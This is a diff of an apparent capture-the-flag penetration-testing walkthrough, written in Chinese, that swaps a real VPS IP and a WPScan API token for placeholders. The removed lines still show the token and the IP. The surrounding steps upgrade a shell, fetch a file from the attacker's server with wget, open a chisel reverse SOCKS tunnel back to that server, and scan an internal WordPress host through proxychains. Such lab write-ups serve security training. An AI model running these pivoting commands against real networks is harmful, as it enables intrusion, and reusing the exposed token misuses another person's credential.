@@ -87,7 +87,7 @@ python -c 'import pty; pty.spawn("/bin/bash")'
 
 ```bash
 python3 -m http.server 2000
-wget http://43.134.9.57:2000/11 -O /tmp
+wget http://<VPS_IP>:2000/11 -O /tmp
 ```
 
 连上来，找一找 flag 位置
@@ -274,7 +274,7 @@ sh-4.2$ ./FScan_2.0.1_linux_x64 -h 172.22.2.0/24
 
 
 # client
-./chisel client 43.134.9.57:8000 R:0.0.0.0:1080:socks
+./chisel client <VPS_IP>:8000 R:0.0.0.0:1080:socks
 ```
 
 ![](https://cdn.nlark.com/yuque/0/2025/png/42994824/1753932424913-94934611-994c-46bd-8eba-733302d9fa3e.png)
@@ -306,7 +306,7 @@ proxychains4 wpscan --url http://172.22.2.18/ --api-token
 
 ```bash
 ┌──(root㉿kali)-[/mnt/hgfs/shared]
-└─# proxychains4 wpscan --url http://172.22.2.18/ --api-token ba4cRMPJWGOg65GtEJZ5F780PRttT3o9sd8CABdBq7U
+└─# proxychains4 wpscan --url http://172.22.2.18/ --api-token <YOUR_WPSCAN_API_TOKEN>
 [proxychains] config file found: /etc/proxychains.conf
 [proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
 [proxychains] DLL init: proxychains-ng 4.17
@@ -324,12 +324,12 @@ _______________________________________________________________
        @_WPScan_, @ethicalhack3r, @erwan_lr, @firefart
 _______________________________________________________________
 
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  wpscan.com:443  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  wpscan.com:443  ...  OK
 [+] URL: http://172.22.2.18/ [172.22.2.18]
 [+] Started: Thu Jul 31 13:24:54 2025
 
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK
 Interesting Finding(s):
 
 [+] Headers
@@ -658,18 +658,18 @@ Interesting Finding(s):
  |  - http://172.22.2.18/wp-content/plugins/wpcargo/readme.txt
 
 [+] Enumerating Config Backups (via Passive and Aggressive Methods)
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK?
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK                                            > (16 / 137) 11.67%  ETA: 00:00:41
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  172.22.2.18:80  ...  OK                                            > (36 / 137) 26.27%  ETA: 00:00:20
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK?
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK                                            > (16 / 137) 11.67%  ETA: 00:00:41
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  172.22.2.18:80  ...  OK                                            > (36 / 137) 26.27%  ETA: 00:00:20
  Checking Config Backups - Time: 00:00:15 <==============================================================================> (137 / 137) 100.00% Time: 00:00:15
 
 [i] No Config Backups Found.
 
-[proxychains] Strict chain  ...  43.134.9.57:1080  ...  wpscan.com:443  ...  OK
+[proxychains] Strict chain  ...  <VPS_IP>:1080  ...  wpscan.com:443  ...  OK
 [+] WPScan DB API OK
  | Plan: free
  | Requests Done (during the scan): 3
